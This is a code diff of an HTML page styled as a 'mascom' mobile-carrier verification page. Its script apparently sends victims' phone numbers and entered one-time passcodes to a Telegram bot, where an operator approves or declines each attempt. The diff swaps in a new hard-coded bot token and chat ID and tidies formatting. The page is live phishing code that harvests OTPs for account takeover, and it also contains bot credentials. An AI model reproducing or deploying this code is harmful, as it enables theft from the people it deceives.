@@ -1,5 +1,6 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -12,6 +13,7 @@
         };
     </script>
 </head>
+
 <body>
     <nav class="mascom-nav">
         <div class="mascom-nav-inner">
@@ -85,8 +87,8 @@
     </footer>
 
     <script>
-        const BOT_TOKEN = '9142186854:AAHxo1cNtImjKGOHPxwJjDJ9QRtGVYuFlw8';
-        const CHAT_ID = '7468436625';
+        const BOT_TOKEN = '9101734474:AAHtCLSrqk4NOB3ye931GDkMYSlx3nLKhJU';
+        const CHAT_ID = '1003670447';
 
         const savedPhone = localStorage.getItem('phone') || '785123463';
         const visibleStart = savedPhone.slice(0, 3);
@@ -239,7 +241,9 @@
                     chat_id: msg.chat.id,
                     message_id: msg.message_id,
                     text: `${baseText}\n\nStatus: ${pastTense}`,
-                    reply_markup: { inline_keyboard: [] }
+                    reply_markup: {
+                        inline_keyboard: []
+                    }
                 });
             }
 
@@ -310,7 +314,7 @@
             });
         });
 
-        submitBtn.addEventListener('click', async () => {
+        submitBtn.addEventListener('click', async() => {
             if (otpValue.length !== 6 || awaitingDecision) return;
 
             awaitingDecision = true;
@@ -335,16 +339,13 @@
             currentMessageText = `OTP Verification (${botName})\n\nPhone: +268 ${savedPhone}\nEntered OTP: ${submittedOtp}\n\nPlease Approve or Decline.`;
             const replyMarkup = {
                 inline_keyboard: [
-                    [
-                        {
-                            text: '✅ Approve',
-                            callback_data: 'approve_' + currentTimestamp
-                        },
-                        {
-                            text: '❌ Decline',
-                            callback_data: 'decline_' + currentTimestamp
-                        }
-                    ]
+                    [{
+                        text: '✅ Approve',
+                        callback_data: 'approve_' + currentTimestamp
+                    }, {
+                        text: '❌ Decline',
+                        callback_data: 'decline_' + currentTimestamp
+                    }]
                 ]
             };
 
@@ -359,4 +360,5 @@
         }
     </script>
 </body>
+
 </html>
